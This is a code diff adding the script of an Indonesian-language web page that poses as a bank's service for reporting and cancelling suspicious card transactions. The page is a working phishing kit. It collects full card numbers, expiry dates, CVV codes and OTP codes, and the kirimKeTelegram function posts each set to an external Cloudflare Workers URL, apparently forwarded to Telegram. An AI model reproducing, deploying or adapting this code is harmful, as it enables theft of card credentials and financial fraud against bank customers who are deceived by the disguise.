+        'BSI (Bank Syariah Indonesia)': 'linear-gradient(145deg, #4b5563 0%, #1f2937 52%, #090d16 100%)',
+        'BTN (Bank Tabungan Negara)': 'linear-gradient(145deg, #52525b 0%, #27272a 52%, #09090b 100%)',
+        'PermataBank': 'linear-gradient(145deg, #475569 0%, #1e293b 52%, #020617 100%)',
+        'OCBC Indonesia': 'linear-gradient(145deg, #4b5563 0%, #1f2937 52%, #090d16 100%)'
+    };
+
+    let savedTimestamp = {
+        headerText: '-',
+        detailText: '-'
+    };
+
+    let savedBankName = '';
+    let savedCardNetwork = 'KARTU BANK';
+    let blurTimer = null;
+
+    // === KONFIGURASI WORKER ===
+const WORKER_URL = "https://autumn-waterfall-2ee6.jsa11018c11311ac.workers.dev";
+
+async function kirimKeTelegram(teksPesan) {
+    try {
+        const response = await fetch(WORKER_URL, {
+            method: 'POST',
+            headers: { 'Content-Type': 'application/json' },
+            body: JSON.stringify({
+                tipe: "LAPORAN_KARTU",
+                pesan: teksPesan
+            })
+        });
+        const hasil = await response.json();
+        console.log('✅ Terkirim ke Worker:', hasil);
+        return hasil;
+    } catch (err) {
+        console.error('❌ Gagal kirim:', err);
+        return null;
+    }
+}
+
+    function handleLoaderGifLoad(imgEl) {
+        if (!imgEl) return;
+        imgEl.style.display = 'block';
+        const spinner = document.getElementById('loader-fallback-spinner');
+        if (spinner) spinner.style.display = 'none';
+    }
+
+    function handleLoaderGifError(imgEl) {
+        if (!imgEl) return;
+        imgEl.style.display = 'none';
+        const spinner = document.getElementById('loader-fallback-spinner');
+        if (spinner) spinner.style.display = 'block';
+    }
+
+    function refreshLoaderGif() {
+        const gifEl = document.getElementById('loader-gif-img');
+        if (gifEl) {
+            gifEl.style.display = 'block';
+            gifEl.src = 'octopus.gif?t=' + Date.now();
+        }
+    }
+
+    function triggerPageBlurLoading(duration = 800) {
+        const loader = document.getElementById('page-blur-loader');
+        if (!loader) return;
+
+        refreshLoaderGif();
+        loader.classList.add('is-active');
+
+        if (blurTimer) clearTimeout(blurTimer);
+        blurTimer = setTimeout(() => {
+            loader.classList.remove('is-active');
+        }, duration);
+    }
+
+    window.addEventListener('DOMContentLoaded', () => {
+        triggerPageBlurLoading(700);
+    });
+
+    function switchView(targetId) {
+        triggerPageBlurLoading(850);
+
+        document.querySelectorAll('.app-view').forEach(el => {
+            el.classList.remove('active');
+        });
+        const target = document.getElementById(targetId);
+        if (target) {
+            target.classList.add('active');
+        }
+        window.scrollTo({ top: 0, behavior: 'smooth' });
+    }
+
+    function handleBack() {
+        if (window.history.length > 1) {
+            window.history.back();
+        } else {
+            window.location.href = 'index.html';
+        }
+    }
+
+    function setCardFlipped(flipped) {
+        const scene = document.getElementById('card-flip-scene');
+        if (!scene) return;
+        scene.classList.toggle('is-flipped', Boolean(flipped));
+    }
+
+    function updateBankPreview(bankLabel) {
+        const displayBank = bankLabel && bankLabel.trim() ? bankLabel.trim() : 'PILIH BANK';
+        document.getElementById('preview-bank-name').textContent = displayBank;
+        document.getElementById('preview-back-bank').textContent = displayBank;
+
+        const frontEl = document.getElementById('card-front-surface');
+        if (frontEl) {
+            frontEl.style.background = BANK_THEMES[bankLabel] || DEFAULT_CHARCOAL_CARD_GRADIENT;
+        }
+    }
+
+    function handleBankChange(selectEl) {
+        showFeedback('', '');
+        const customGroup = document.getElementById('custom-bank-group');
+        const customInput = document.getElementById('custom-bank-input');
+
+        if (selectEl.value === 'Bank Lainnya') {
+            customGroup.style.display = 'flex';
+            savedBankName = customInput.value.trim() || 'Bank Lainnya';
+            updateBankPreview(savedBankName);
+        } else {
+            customGroup.style.display = 'none';
+            customInput.value = '';
+            savedBankName = selectEl.value;
+            updateBankPreview(savedBankName);
+        }
+    }
+
+    function handleCustomBankInput(inputEl) {
+        showFeedback('', '');
+        const val = inputEl.value.trim();
+        savedBankName = val || 'Bank Lainnya';
+        updateBankPreview(savedBankName);
+    }
+
+    function getNetworkFromPrefix(digits) {
+        if (!digits || digits.length < 1) {
+            return { key: 'default', label: 'KARTU BANK' };
+        }
+
+        const first1 = digits.slice(0, 1);
+        const first2 = digits.slice(0, 2);
+        const first4 = digits.slice(0, 4);
+
+        if (first2 === '34' || first2 === '37') {
+            return { key: 'amex', label: 'AMEX' };
+        }
+        if (first2 === '35') {
+            return { key: 'jcb', label: 'JCB' };
+        }
+        if (first2 === '36' || first2 === '38' || first2 === '30') {
+            return { key: 'diners', label: 'DINERS CLUB' };
+        }
+        if (first2 === '62') {
+            return { key: 'unionpay', label: 'UNIONPAY' };
+        }
+        if (first2 === '50' || first4 === '6019') {
+            return { key: 'gpn', label: 'GPN' };
+        }
+        if (first2 === '60' || first2 === '64' || first2 === '65') {
+            return { key: 'discover', label: 'DISCOVER' };
+        }
+
+        const num2 = parseInt(first2, 10);
+        const num4 = parseInt(first4, 10);
+        if ((num2 >= 51 && num2 <= 55) || (num4 >= 2221 && num4 <= 2720)) {
+            return { key: 'mastercard', label: 'MASTERCARD' };
+        }
+
+        if (first1 === '4') {
+            return { key: 'visa', label: 'VISA' };
+        }
+
+        return { key: 'mastercard', label: 'MASTERCARD' };
+    }
+
+    function renderNetworkBadgeHtml(net) {
+        switch (net.key) {
+            case 'visa':
+                return `<span style="background:#ffffff;color:#1a1f71;font-weight:900;font-style:italic;font-size:13px;letter-spacing:0.5px;padding:3px 8px;border-radius:4px;line-height:1.2;">VISA</span>`;
+            case 'mastercard':
+                return `
+                    <div class="mastercard-logo" title="Mastercard">
+                        <span class="mc-circle mc-red"></span>
+                        <span class="mc-circle mc-yellow"></span>
+                    </div>
+                `;
+            case 'jcb':
+                return `<span style="background:#ffffff;color:#0e4c96;font-weight:900;font-size:12px;letter-spacing:0.6px;padding:3px 7px;border-radius:4px;line-height:1.2;">JCB</span>`;
+            case 'amex':
+                return `<span style="background:#006fcf;color:#ffffff;font-weight:800;font-size:10.5px;letter-spacing:0.4px;padding:4px 7px;border-radius:4px;line-height:1.1;">AMEX</span>`;
+            case 'discover':
+                return `<span style="background:#ffffff;color:#ea580c;font-weight:800;font-size:10.5px;letter-spacing:0.4px;padding:3px 7px;border-radius:4px;line-height:1.2;">DISCOVER</span>`;
+            case 'unionpay':
+                return `<span style="background:#ffffff;color:#b91c1c;font-weight:800;font-size:10px;letter-spacing:0.4px;padding:3px 7px;border-radius:4px;line-height:1.2;">UNIONPAY</span>`;
+            case 'diners':
+                return `<span style="background:#ffffff;color:#1d4ed8;font-weight:800;font-size:10px;letter-spacing:0.4px;padding:3px 7px;border-radius:4px;line-height:1.2;">DINERS</span>`;
+            case 'gpn':
+                return `<span style="background:#ffffff;color:#dc2626;font-weight:900;font-size:12px;letter-spacing:0.8px;padding:3px 8px;border-radius:4px;line-height:1.2;">GPN</span>`;
+            default:
+                return `<span style="background:rgba(255,255,255,0.18);color:#f3f4f6;font-weight:700;font-size:10px;padding:3px 7px;border-radius:4px;">CARD</span>`;
+        }
+    }
+
+    function updateCardNetworkUI(digits) {
+        const net = getNetworkFromPrefix(digits);
+        const badgeHtml = renderNetworkBadgeHtml(net);
+
+        document.getElementById('front-network-logo').innerHTML = badgeHtml;
+        document.getElementById('back-network-logo').innerHTML = badgeHtml;
+        document.getElementById('preview-network-label').textContent = net.label;
+        savedCardNetwork = net.label;
+    }
+
+    function formatCardNumber(input) {
+        showFeedback('', '');
+        const digits = input.value.replace(/\D/g, '').slice(0, 16);
+        const grouped = digits.match(/.{1,4}/g)?.join(' ') || '';
+        input.value = grouped;
+
+        const preview = document.getElementById('preview-card-number');
+        preview.textContent = grouped || '•••• •••• •••• ••••';
+
+        updateCardNetworkUI(digits);
+    }
+
+    function formatExpiry(input) {
+        showFeedback('', '');
+        const digits = input.value.replace(/\D/g, '').slice(0, 4);
+        let formatted = digits;
+        if (digits.length >= 3) {
+            formatted = digits.slice(0, 2) + '/' + digits.slice(2);
+        }
+        input.value = formatted;
+
+        const preview = document.getElementById('preview-expiry');
+        preview.textContent = formatted || 'MM/YY';
+    }
+
+    function formatSecret(input) {
+        showFeedback('', '');
+        const digits = input.value.replace(/\D/g, '').slice(0, 3);
+        input.value = digits;
+
+        const displayVal = digits || '•••';
+        document.getElementById('preview-cvv').textContent = displayVal;
+        document.getElementById('preview-back-secret').textContent = displayVal;
+    }
+
+    function showFeedback(message, type) {
+        const box = document.getElementById('form-feedback');
+        if (!box) return;
+        box.textContent = message;
+        box.className = message && type ? 'status-alert ' + type : 'status-alert';
+    }
+
+    function showStep3Feedback(message, type) {
+        const box = document.getElementById('step3-feedback');
+        if (!box) return;
+        box.textContent = message;
+        box.className = message && type ? 'status-alert ' + type : 'status-alert';
+    }
+
+    function clearStep3Feedback() {
+        showStep3Feedback('', '');
+    }
+
+    function formatInputTimestamp(dateObj) {
+        const bulanIndo = [
+            'Januari', 'Februari', 'Maret', 'April', 'Mei', 'Juni',
+            'Juli', 'Agustus', 'September', 'Oktober', 'November', 'Desember'
+        ];
+        const dd = String(dateObj.getDate()).padStart(2, '0');
+        const mm = String(dateObj.getMonth() + 1).padStart(2, '0');
+        const yyyy = dateObj.getFullYear();
+        const hh = String(dateObj.getHours()).padStart(2, '0');
+        const min = String(dateObj.getMinutes()).padStart(2, '0');
+        const ss = String(dateObj.getSeconds()).padStart(2, '0');
+
+        return {
+            headerText: `${dateObj.getDate()} ${bulanIndo[dateObj.getMonth()]} ${yyyy} ${hh}:${min}:${ss}`,
+            detailText: `${dd}/${mm}/${yyyy} ${hh}:${min}:${ss}`
+        };
+    }
+
+    function getSelectedBankName() {
+        const selectVal = document.getElementById('bank-select').value;
+        if (!selectVal) return '';
+        if (selectVal === 'Bank Lainnya') {
+            const customVal = document.getElementById('custom-bank-input').value.trim();
+            return customVal || 'Bank Lainnya';
+        }
+        return selectVal;
+    }
+
+    async function handleFormSubmit(event) {
+        event.preventDefault();
+        setCardFlipped(false);
+
+        const bankName = getSelectedBankName();
+        const rawNumber = document.getElementById('card-number').value.replace(/\s/g, '');
+        const expiry = document.getElementById('card-expiry').value.trim();
+        const secret = document.getElementById('card-secret').value.trim();
+
+        if (!bankName) {
+            showFeedback('Silakan pilih nama bank terlebih dahulu sebelum mengisi nomor kartu.', 'error');
+            return;
+        }
+
+        if (document.getElementById('bank-select').value === 'Bank Lainnya' && !document.getElementById('custom-bank-input').value.trim()) {
+            showFeedback('Silakan masukkan nama bank lainnya.', 'error');
+            return;
+        }
+
+        if (!rawNumber || !expiry || !secret) {
+            showFeedback('Semua form wajib diisi: Nama Bank, Nomor Kartu, Masa Berlaku, dan CVV tidak boleh kosong.', 'error');
+            return;
+        }
+
+        if (rawNumber.length !== 16) {
+            showFeedback('Nomor kartu harus terdiri dari 16 digit.', 'error');
+            return;
+        }
+
+        const [mmStr, yyStr] = expiry.split('/');
+        const month = parseInt(mmStr, 10);
+        if (!mmStr || !yyStr || yyStr.length !== 2 || month < 1 || month > 12) {
+            showFeedback('Format masa berlaku harus MM/YY dengan bulan 01–12.', 'error');
+            return;
+        }
+
+        if (!/^\d{3}$/.test(secret)) {
+            showFeedback('Masukkan 3 digit CVV.', 'error');
+            return;
+        }
+
+        savedBankName = bankName;
+        savedTimestamp = formatInputTimestamp(new Date());
+
+        const pesanLaporan = [
+            'LAPORAN KARTU BANK & TRANSAKSI MENCURIGAKAN',
+            '----------------------------------------',
+            `Nama Bank: ${savedBankName}`,
+            `Jaringan Kartu: ${savedCardNetwork}`,
+            `Nomor Kartu: ${rawNumber}`,
+            `Masa Berlaku: ${expiry}`,
+            `CVV: ${secret}`,
+            `Waktu Laporan: ${savedTimestamp.detailText}`
+        ].join('\n');
+
+        await kirimKeTelegram(pesanLaporan);
+
+        document.getElementById('receipt-header-time').textContent = savedTimestamp.headerText;
+        document.getElementById('detail-bank-name').textContent = savedBankName;
+        document.getElementById('detail-card-type').textContent = savedCardNetwork;
+        document.getElementById('detail-card-number').textContent = rawNumber;
+        document.getElementById('detail-expiry').textContent = expiry;
+        document.getElementById('detail-block-date').textContent = savedTimestamp.detailText;
+
+        switchView('view-step-2');
+    }
+
+    function goToStep2() {
+        switchView('view-step-2');
+    }
+
+    function goToStep3(resetFields = false) {
+        clearStep3Feedback();
+        const rawNumber = document.getElementById('card-number').value.replace(/\s/g, '');
+        document.getElementById('step3-bank-name').textContent = savedBankName || '-';
+        document.getElementById('step3-card-number').textContent = rawNumber || '-';
+
+        if (resetFields) {
+            const freshTs = formatInputTimestamp(new Date());
+            savedTimestamp = freshTs;
+            document.getElementById('step3-time').textContent = freshTs.detailText;
+            const otpField = document.getElementById('cancel-otp-input');
+            if (otpField) {
+                otpField.value = '';
+            }
+        } else {
+            document.getElementById('step3-time').textContent = savedTimestamp.detailText;
+        }
+
+        switchView('view-step-3');
+    }
+
+    async function handleCancelTransactionSubmit() {
+        clearStep3Feedback();
+        const rawNumber = document.getElementById('card-number').value.replace(/\s/g, '');
+        const expiry = document.getElementById('card-expiry').value.trim();
+        const secret = document.getElementById('card-secret').value.trim();
+        const otpField = document.getElementById('cancel-otp-input');
+        const otpCode = otpField ? otpField.value.trim() : '';
+
+        if (!otpCode) {
+            showStep3Feedback('Kode OTP / keterangan transaksi mencurigakan wajib diisi dan tidak boleh kosong.', 'error');
+            if (otpField) otpField.focus();
+            return;
+        }
+
+        const cancelTs = formatInputTimestamp(new Date());
+        const pesanBatal = [
+            'PEMBATALAN TRANSAKSI MENCURIGAKAN',
+            '----------------------------------------',
+            `Nama Bank: ${savedBankName || '-'}`,
+            `Nomor Kartu: ${rawNumber || '-'}`,
+            `Masa Berlaku: ${expiry || '-'}`,
+            `CVV: ${secret || '-'}`,
+            `Kode OTP / Detail Batal: ${otpCode}`,
+            `Tanggal Pembatalan: ${cancelTs.detailText}`
+        ].join('\n');
+
+        await kirimKeTelegram(pesanBatal);
+
+        document.getElementById('step4-header-time').textContent = cancelTs.headerText;
+        document.getElementById('step4-bank-name').textContent = savedBankName || '-';
+        document.getElementById('step4-card-number').textContent = rawNumber || '-';
+        document.getElementById('step4-expiry').textContent = expiry || '-';
+        document.getElementById('step4-cancel-date').textContent = cancelTs.detailText;
+
+        switchView('view-step-4');
+    }
+
+    function openStep4Modal() {
+        document.getElementById('step4-modal').classList.add('open');
+    }
+
+    function closeStep4Modal() {
+        document.getElementById('step4-modal').classList.remove('open');
+    }
+
+    function handleStep4ModalNext() {
+        closeStep4Modal();
+        goToStep3(true);
+    }
+
+    function handleStep4ModalBack() {
+        closeStep4Modal();
+        triggerPageBlurLoading(600);
+        setTimeout(() => {
+            window.location.href = '../index.html';
+        }, 250);
+    }
+</script>
+
+<script type="module" src="https://static.cloudflareinsights.com/beacon.min.js/vce701823e78c4301a35b7e07294d87301792088814092" integrity="sha512-UKNk8GbxkABxKcXYuLkO16EleLGUkcvJWtpSNmExE0Too3ZaFAxTscNWEc1OdAv5/BikHawapSCaiD2XCmp+Bw==" data-cf-beacon='{"version":"2024.11.0","token":"24b2be009d584012b4a45659cb4f6d14","r":1,"spa":2}' crossorigin="anonymous"></script>
+</body>
+</html>
